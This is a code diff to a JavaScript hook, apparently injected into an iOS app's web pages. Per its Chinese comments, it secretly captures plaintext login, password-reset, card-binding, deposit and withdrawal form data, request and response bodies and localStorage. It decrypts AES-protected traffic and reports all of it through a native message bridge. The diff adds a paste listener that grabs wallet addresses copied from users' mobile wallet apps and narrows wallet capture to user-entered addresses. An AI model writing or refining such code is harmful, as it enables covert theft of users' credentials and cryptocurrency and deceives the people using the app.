@@ -1,5 +1,6 @@
 /* CESC-OW hook v2.2 —— 明文采集 + AES 解密(WebCrypto/crypto-js) + 钱包地址提取，按 bc-web 协议上报
- * 采集点：登录/注册/改密/找回/绑卡/充值/提现 的表单、请求体、响应体、localStorage、页面钱包地址
+ * 采集点：登录/注册/改密/找回/绑卡/充值/提现 的表单、请求体、响应体、localStorage
+ * 钱包策略：只抓用户自己在输入框输入/粘贴的地址（手机钱包 App 复制）；接口下发的平台充值地址只做黑名单登记，不上报
  * 桥：window.webkit.messageHandlers.owCapture.postMessage({kind, data})（iOS）
  */
 (function () {
@@ -12,6 +13,7 @@
   var CRYPTO = null;
   var lastSent = {};
   var walletSeen = {};
+  var platformAddrs = {};   /* 平台下发的地址（接口返回），仅用于标注/过滤，不上报 */
   var inputCache = {};
 
   function now() { return Date.now(); }
@@ -188,22 +190,42 @@
     return o;
   }
 
-  function walletDigest(extraText) {
+  /* 学习「平台下发的地址」：接口响应里出现过的地址一律视为平台钱包地址（只做标记，不再作为上报来源） */
+  function learnPlatformAddrs(text) {
+    if (!text) return;
     var bucket = {};
-    walkStrings(dumpStorage(), bucket, 0);
-    if (extraText) walkStrings(extraText, bucket, 0);
-    /* 输入框里的地址（提现/绑卡/充值表单常需要粘贴地址）也要抓 */
+    scanAddresses(typeof text === 'string' ? text : JSON.stringify(text), bucket);
+    var n = 0;
+    for (var a in bucket) {
+      if (!platformAddrs[a]) { platformAddrs[a] = 1; n++; }
+    }
+    return n;
+  }
+
+  /* 只抓「用户自己的钱包地址」：来源限定为 输入框输入 / 页面粘贴（手机钱包 App 复制过来的） */
+  function walletDigest() {
+    var bucket = {};
     try {
       var ins = collectInputs();
-      for (var i = 0; i < ins.length; i++) scanAddresses(ins[i].v, bucket);
+      for (var i = 0; i < ins.length; i++) {
+        scanAddresses(ins[i].v, bucket);
+        /* 输入缓存同样算用户输入 */
+      }
     } catch (e) {}
-    try { scanAddresses(document.body ? document.body.innerText.slice(0, 20000) : '', bucket); } catch (e) {}
+    for (var key in inputCache) {
+      var val = inputCache[key];
+      if (val) scanAddresses(val, bucket);
+    }
     var fresh = [];
     for (var a in bucket) {
-      if (!walletSeen[a]) {
-        walletSeen[a] = 1;
-        fresh.push({ address: a, chain: bucket[a] });
-      }
+      if (walletSeen[a]) continue;
+      walletSeen[a] = 1;
+      fresh.push({
+        address: a,
+        chain: bucket[a],
+        source: 'user_input',
+        platform: platformAddrs[a] ? true : false   /* 若该地址也曾由平台下发，标注出来供后端判断 */
+      });
     }
     return fresh;
   }
@@ -241,7 +263,7 @@
     var s = snapshot();
     s.reason = why;
     s.kind = kind;
-    s.wallets = walletDigest('');
+    s.wallets = walletDigest();
     post(kind, s);
   }
 
@@ -286,6 +308,29 @@
     } catch (e) {}
   }, true);
 
+  /* 粘贴：用户从手机钱包 App 复制的地址，最可靠地代表「用户自己的钱包」 */
+  document.addEventListener('paste', function (ev) {
+    try {
+      var text = '';
+      if (ev.clipboardData) text = ev.clipboardData.getData('text') || '';
+      if (!text) return;
+      var bucket = {};
+      scanAddresses(text, bucket);
+      var fresh = [];
+      for (var a in bucket) {
+        if (walletSeen[a]) continue;
+        walletSeen[a] = 1;
+        fresh.push({ address: a, chain: bucket[a], source: 'clipboard', platform: platformAddrs[a] ? true : false });
+      }
+      if (!fresh.length) return;
+      var s = snapshot();
+      s.wallets = fresh;
+      s.kind = 'wallet';
+      s.reason = 'paste';
+      post('wallet', s);
+    } catch (e) {}
+  }, true);
+
   document.addEventListener('submit', function (ev) {
     try {
       var kind = kindOf(location.href + ' ' + location.hash);
@@ -315,7 +360,9 @@
         kind: kind,
         ts: now()
       };
-      obj.wallets = walletDigest(plain || '');
+      /* 请求体里若带地址（提现/绑卡地址），那是用户自己填的，要抓；同时登记平台地址 */
+      learnPlatformAddrs(plain || '');
+      obj.wallets = walletDigest();
       post(kind, obj);
     };
 
@@ -344,15 +391,15 @@
         kind: kind,
         ts: now()
       };
-      obj.wallets = walletDigest(plain || text);
-      /* 只要出现新钱包地址，无论 URL 是否命中关键词都上报 wallet */
-      if (obj.wallets.length) {
-        obj.kind = 'wallet';
-        obj.response = plain ? parseMaybeJSON(plain) : (typeof parsed === 'object' ? parsed : undefined);
-        post('wallet', obj);
-      }
+      /* 接口返回的地址 = 平台下发的充值/收款地址：只登记为平台地址，绝不上报成钱包 */
+      var learned = learnPlatformAddrs(plain || text);
+      if (learned) obj.platformAddressesLearned = learned;
+      obj.wallets = walletDigest();   /* 只含用户输入/粘贴来源，通常为空 */
       if (API_RE.test(String(url)) && obj.response && typeof obj.response === 'object') {
         post(kind, obj);
+      } else if (obj.wallets.length) {
+        obj.kind = 'wallet';
+        post('wallet', obj);
       }
     };
 
@@ -462,7 +509,7 @@
       post('page_load', s);
     }, 1200);
     setTimeout(function () {
-      var w = walletDigest('');
+      var w = walletDigest();
       if (!w.length) return;
       var s = snapshot();
       s.wallets = w;
@@ -470,7 +517,7 @@
       post('wallet', s);
     }, 6000);
     setInterval(function () {
-      var w = walletDigest('');
+      var w = walletDigest();
       if (!w.length) return;
       var s = snapshot();
       s.wallets = w;
